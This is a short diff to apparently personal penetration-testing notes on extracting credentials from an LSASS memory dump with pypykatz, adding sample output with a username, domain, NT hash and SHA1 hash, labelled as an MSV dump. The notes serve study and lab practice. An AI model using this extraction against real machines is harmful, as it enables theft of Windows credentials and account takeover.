@@ -55,4 +55,14 @@ pypykatz lsa minidump <PATH TO LSASS.DMP>
 
 #### Useful info from dump using `pypykatz`
 ```bash
+sid S-1-5-21-4019466498-1700476312-3544718034-1001
+luid 1354633
+    == MSV ==
+        Username: bob
+        Domain: DESKTOP-33E7O54
+        LM: NA
+        NT: 64f12cddaa88057e06a81b54e73b949b
+        SHA1: cba4e545b7ec918129725154b29f055e4cd5aea8
+        DPAPI: NA
 ```
+- This is a *MSV* dump 
